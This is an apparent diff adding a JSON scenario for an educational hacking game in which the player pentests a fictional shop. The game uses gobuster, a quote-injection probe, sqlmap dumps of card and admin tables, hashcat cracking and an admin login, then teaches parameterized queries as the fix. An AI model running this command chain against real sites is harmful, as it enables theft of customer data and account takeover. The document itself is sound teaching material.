@@ -1,0 +1,171 @@
+{
+  "meta": {
+    "id": "sql_injection",
+    "title": "Broken Queries",
+    "tagline": "The database never lies. It just talks to everyone.",
+    "genre": "Web Application Attack",
+    "difficulty": 2,
+    "chapters": 3,
+    "color": "#ff6b35",
+    "icon": "🔧",
+    "cover_bg": "#0d0400"
+  },
+  "chapters": [
+    {
+      "id": "ch1",
+      "title": "Chapter 1",
+      "subtitle": "Finding the Crack",
+      "scenes": [
+        {
+          "id": "start",
+          "type": "story",
+          "image": "https://images.unsplash.com/photo-1555066931-4365d14bab8c?w=900&q=80&fit=crop",
+          "image_caption": "Target: ShopZone e-commerce platform",
+          "location": "📍  ShopZone.com  |  Web App Pentest  |  Day 1",
+          "panels": [
+            { "type": "narration", "text": "ShopZone. 120,000 customers. Stores card data, shipping addresses, purchase history." },
+            { "type": "narration", "text": "You've been hired to find vulnerabilities before someone else does. The scope: the entire web application." },
+            { "type": "dialogue", "speaker": "YOU", "text": "Every input field is a potential door. Let's see which ones are unlocked." }
+          ],
+          "terminal": [],
+          "choices": [
+            { "text": "Start with directory enumeration", "next": "enum", "score": 100 }
+          ]
+        },
+        {
+          "id": "enum",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1526374965328-7f61d4dc18c5?w=900&q=80&fit=crop",
+          "image_caption": "Directory enumeration — hidden admin panel found",
+          "location": "🕷  Web Recon  |  shopzone.com  |  08:45 AM",
+          "panels": [
+            { "type": "narration", "text": "You start with directory busting. The site has more hidden pages than the sitemap shows." }
+          ],
+          "terminal": [
+            { "cmd": "gobuster dir -u https://shopzone.com -w /usr/share/wordlists/dirb/common.txt", "delay": 900, "output": "/admin        (Status: 200)\n/api          (Status: 200)\n/backup       (Status: 403)\n/products     (Status: 200)\n/search       (Status: 200)  ← injectable?\n/user/profile (Status: 200)" },
+            { "cmd": "curl -s 'https://shopzone.com/products?id=1'", "delay": 400, "output": "HTTP 200 OK\n{\"id\":1,\"name\":\"Laptop Stand\",\"price\":29.99}" }
+          ],
+          "panels_after": [
+            { "type": "dialogue", "speaker": "YOU", "text": "The product ID parameter is passed directly to the database. Classic. Let's test it." }
+          ],
+          "choices": [
+            { "text": "Test the product ID for SQL injection", "next": "sqli", "score": 150 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch2",
+      "title": "Chapter 2",
+      "subtitle": "Cracking the Database",
+      "scenes": [
+        {
+          "id": "sqli",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1629654297299-c8506221ca97?w=900&q=80&fit=crop",
+          "image_caption": "SQLMap — full database compromise",
+          "location": "🔥  SQL Injection  |  /products endpoint  |  09:10 AM",
+          "panels": [
+            { "type": "narration", "text": "You pass a single quote to the product ID. The server returns a database error. The application is vulnerable." }
+          ],
+          "terminal": [
+            { "cmd": "curl 'https://shopzone.com/products?id=1\''" , "delay": 400, "output": "ERROR 1064 (42000): You have an error in your SQL syntax near \"'1'' at line 1\n[!] SQL error exposed — unparameterized query confirmed" },
+            { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' --dbs --batch --level=3", "delay": 1800, "output": "[INFO] GET parameter 'id' is injectable\n[INFO] injection type: UNION query\n\nAvailable databases:\n  [*] information_schema\n  [*] shopzone_prod\n  [*] shopzone_analytics" },
+            { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' -D shopzone_prod --tables", "delay": 1200, "output": "Tables in shopzone_prod:\n  customers (120,847 rows)\n  orders\n  payment_cards\n  admin_users" },
+            { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' -D shopzone_prod -T payment_cards --dump --batch", "delay": 2000, "output": "[!!!] Dumping payment_cards table...\n\n| id | card_number      | cvv | expiry | holder          |\n|----|-----------------|-----|--------|-----------------|\n|  1 | 4532-xxxx-xxxx-1234 | *** | 12/26 | John Smith      |\n|  2 | 5200-xxxx-xxxx-5678 | *** | 08/25 | Sarah Johnson   |\n  ...\n[+] 120,847 records accessible" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "120,847 payment cards. In a pentest context you stop here and document. In a real attack, this is a $50M data breach." },
+            { "type": "dialogue", "speaker": "YOU", "text": "Database fully compromised. Time to check the admin panel." }
+          ],
+          "choices": [
+            { "text": "Escalate to admin panel access", "next": "admin", "score": 300 }
+          ]
+        },
+        {
+          "id": "admin",
+          "type": "hack",
+          "image": "https://images.unsplash.com/photo-1558494949-ef010cbdcc31?w=900&q=80&fit=crop",
+          "image_caption": "Admin credentials cracked — full control",
+          "location": "👑  Admin Escalation  |  /admin  |  09:47 AM",
+          "panels": [
+            { "type": "narration", "text": "The admin_users table has password hashes. You dump them." }
+          ],
+          "terminal": [
+            { "cmd": "sqlmap -u 'https://shopzone.com/products?id=1' -D shopzone_prod -T admin_users --dump", "delay": 800, "output": "admin_users:\n| admin | $2y$10$abc123... | superadmin |\n| dev   | $2y$10$xyz789... | developer  |" },
+            { "cmd": "hashcat -m 3200 admin_hash.txt /usr/share/wordlists/rockyou.txt", "delay": 1000, "output": "$2y$10$abc123...:shopzone_admin_2024\n\nSession: Cracked in 4m 12s" },
+            { "cmd": "curl -X POST https://shopzone.com/admin/login -d 'user=admin&pass=shopzone_admin_2024'", "delay": 400, "output": "HTTP 200 OK\nSet-Cookie: admin_session=eyJhbGci...\n[+] Admin panel access: GRANTED" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "Full admin access. 120,847 customers. Every order. Every card. Every address. All exposed from one unescaped quote character." }
+          ],
+          "choices": [
+            { "text": "Document and report to client", "next": "report", "score": 400 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch3",
+      "title": "Chapter 3",
+      "subtitle": "The Fix",
+      "scenes": [
+        {
+          "id": "report",
+          "type": "story",
+          "image": "https://images.unsplash.com/photo-1450101499163-c8848c66ca85?w=900&q=80&fit=crop",
+          "image_caption": "Critical report delivered — emergency patch issued",
+          "location": "⚠️  Emergency Patch  |  ShopZone Dev Team  |  Day 2",
+          "panels": [
+            { "type": "narration", "text": "The CTO gets your report at 6 AM. They take the site down for emergency patching by 7 AM." },
+            { "type": "dialogue", "speaker": "CTO", "text": "One query. One parameter. Everything exposed. How long has this been there?" },
+            { "type": "dialogue", "speaker": "YOU", "text": "Probably since launch. The fix is one line: parameterized queries. Every query. No exceptions." }
+          ],
+          "terminal": [
+            { "cmd": "# Vulnerable code", "delay": 200, "output": "# BEFORE (vulnerable):\n  query = \"SELECT * FROM products WHERE id = \" + request.args['id']\n\n# AFTER (secure):\n  query = \"SELECT * FROM products WHERE id = ?\"\n  cursor.execute(query, (request.args['id'],))" }
+          ],
+          "choices": [
+            { "text": "[ MISSION COMPLETE — VIEW DEBRIEF ]", "next": "__end__", "score": 500 }
+          ]
+        }
+      ]
+    }
+  ],
+  "debrief": {
+    "title": "🔧  BROKEN QUERIES — COMPLETE",
+    "sections": [
+      {
+        "label": "HOW THE ATTACK WORKED",
+        "color": "#ff0040",
+        "items": [
+          "Product ID passed directly into SQL query without sanitisation",
+          "UNION injection allowed reading any table in the database",
+          "120,847 payment card records accessible in minutes",
+          "Admin hash cracked via dictionary attack (bcrypt in 4 min)",
+          "Full admin panel control from a single URL parameter"
+        ]
+      },
+      {
+        "label": "REAL WORLD SCALE",
+        "color": "#ff9500",
+        "items": [
+          "SQL injection is #3 in OWASP Top 10 2023",
+          "Average cost of a web breach: $4.45M (IBM 2023)",
+          "Heartland Payment Systems breach: 130M cards via SQLi",
+          "TalkTalk breach: 157,000 customers, £77M fine, SQLi root cause"
+        ]
+      },
+      {
+        "label": "FIXES",
+        "color": "#ff6b35",
+        "items": [
+          "Parameterized queries / prepared statements — everywhere",
+          "ORM frameworks abstract SQL and prevent injection by default",
+          "WAF rules to block common SQLi signatures",
+          "Least privilege: app DB user should only SELECT, not admin",
+          "Error messages: never expose raw DB errors to users"
+        ]
+      }
+    ]
+  }
+}
